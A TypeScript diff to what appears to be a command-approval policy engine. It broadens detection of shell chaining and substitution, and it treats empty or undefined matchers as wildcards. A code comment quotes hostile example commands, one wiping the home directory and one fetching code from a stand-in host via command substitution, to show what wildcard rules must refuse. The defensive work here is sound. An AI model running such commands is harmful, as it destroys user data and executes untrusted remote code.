@@ -155,7 +155,7 @@ function compileMatchers(match: PolicyMatch): CompiledMatchers {
  * of these is not "one command", so `git *` must not approve
  * `git status; rm -rf ~` or `git $(curl evil.sh)`.
  */
-const SHELL_COMPOUND = /[;&|`$<>\n\r\\]/;
+const SHELL_COMPOUND = /[;&|`$<>\n\r\\(){}]/;
 
 /** A path that walks out of wherever its glob was meant to confine it. */
 const PATH_ESCAPE = /(^|[\\/])\.\.([\\/]|$)|\0/;
@@ -173,25 +173,16 @@ const PERMISSIVE: ReadonlySet<PolicyAction> = new Set(['allow_once', 'allow_alwa
  * command or an escaping path. Only an exact, literal pattern — the user wrote out
  * that whole string — may approve one.
  */
+const isWildcardMatcher = (pattern: string | undefined): boolean =>
+  pattern === undefined || pattern === '' || pattern === '*' || isGlob(pattern);
+
 const wildcardRefusal = (rule: PolicyRule, intent: PolicyIntent): string | null => {
   if (!PERMISSIVE.has(rule.action)) return null;
   const { command, path } = rule.match;
-  if (
-    intent.command !== undefined &&
-    command !== undefined &&
-    command !== '' &&
-    (command === '*' || isGlob(command)) &&
-    isCompoundCommand(intent.command)
-  ) {
+  if (intent.command !== undefined && isWildcardMatcher(command) && isCompoundCommand(intent.command)) {
     return `command contains shell chaining/substitution/redirection; wildcard rule ${rule.index} cannot allow it`;
   }
-  if (
-    intent.path !== undefined &&
-    path !== undefined &&
-    path !== '' &&
-    (path === '*' || isGlob(path)) &&
-    isEscapingPath(intent.path)
-  ) {
+  if (intent.path !== undefined && isWildcardMatcher(path) && isEscapingPath(intent.path)) {
     return `path contains '..' or NUL; wildcard rule ${rule.index} cannot allow it`;
   }
   return null;
